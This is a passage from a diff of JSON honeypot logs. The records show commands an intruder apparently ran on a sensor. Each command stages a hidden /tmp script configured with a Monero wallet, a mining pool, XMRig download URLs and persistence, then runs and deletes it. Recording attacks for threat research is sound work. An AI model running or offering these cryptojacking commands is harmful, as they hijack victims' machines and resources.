+          "command": "umask 077; cat > '/tmp/.xmrp.22.3942860' && ADDR='86dUB9nfevZBA63EEQ4bAvhpmohm6kwFXDNZu5L2HfryLbc9qjq2JRMaugzFHc62NabNLtns38a41DiFWEzuKoCnFq13nUS' POOL='pool.hashvault.pro:443' PTLS='1' RIG='rig' HINT='50' THREADS='4' DO_XMRIG='1' PERSIST='1' SMODE='auto' URL64='https://github.com/xmrig/xmrig/releases/download/v6.26.0/xmrig-6.26.0-linux-static-x64.tar.gz' URLARM='https://github.com/xmrig/xmrig/releases/download/v6.22.2/xmrig-6.22.2-linux-static-arm64.tar.gz' SHA64='fc6f8ae5f64e4f17481f7e3be29a1c56949f216a998414188003eae1db20c9e5' bash '/tmp/.xmrp.22.3942860'; r=$?; rm -f '/tmp/.xmrp.22.3942860'; exit $r"
+        },
+        {
+          "id": 45166332,
+          "sensor": "hp-vultr-ams-01",
+          "session": "de206bae2c6d",
+          "occurred": "2026-11-02 17:26:19.359694+00:00",
+          "src_ip": "158.178.158.86",
+          "command": "umask 077; cat > '/tmp/.xmrp.22.1850272' && ADDR='86dUB9nfevZBA63EEQ4bAvhpmohm6kwFXDNZu5L2HfryLbc9qjq2JRMaugzFHc62NabNLtns38a41DiFWEzuKoCnFq13nUS' POOL='pool.hashvault.pro:443' PTLS='1' RIG='rig' HINT='50' THREADS='4' DO_XMRIG='1' PERSIST='1' SMODE='auto' URL64='https://github.com/xmrig/xmrig/releases/download/v6.26.0/xmrig-6.26.0-linux-static-x64.tar.gz' URLARM='https://github.com/xmrig/xmrig/releases/download/v6.22.2/xmrig-6.22.2-linux-static-arm64.tar.gz' SHA64='fc6f8ae5f64e4f17481f7e3be29a1c56949f216a998414188003eae1db20c9e5' PAYT='360' DO_BUILD='1' sh '/tmp/.xmrp.22.1850272'; r=$?; rm -f '/tmp/.xmrp.22.1850272'; exit $r"
+        }
+      ]
+    }
+  ]
+}
